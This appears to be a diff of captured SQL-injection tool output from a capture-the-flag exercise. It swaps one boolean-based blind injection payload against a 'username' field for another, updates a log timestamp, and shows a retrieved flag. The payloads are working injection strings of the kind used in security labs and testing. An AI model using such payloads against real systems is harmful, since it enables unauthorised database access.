@@ -3,6 +3,6 @@
 {"available":true}
    <- FALSE
     Type: boolean-based blind
-    Payload: username=admin' AND 9306=9306 AND 'qxFN'='qxFN
-[13:10:18] [INFO] retrieved: FLAG{one_bit_at_a_time}
+    Payload: username=admin' AND 4430=4430 AND 'aVSK'='aVSK
+[23:22:26] [INFO] retrieved: FLAG{one_bit_at_a_time}
 [+] FLAG: FLAG{one_bit_at_a_time}
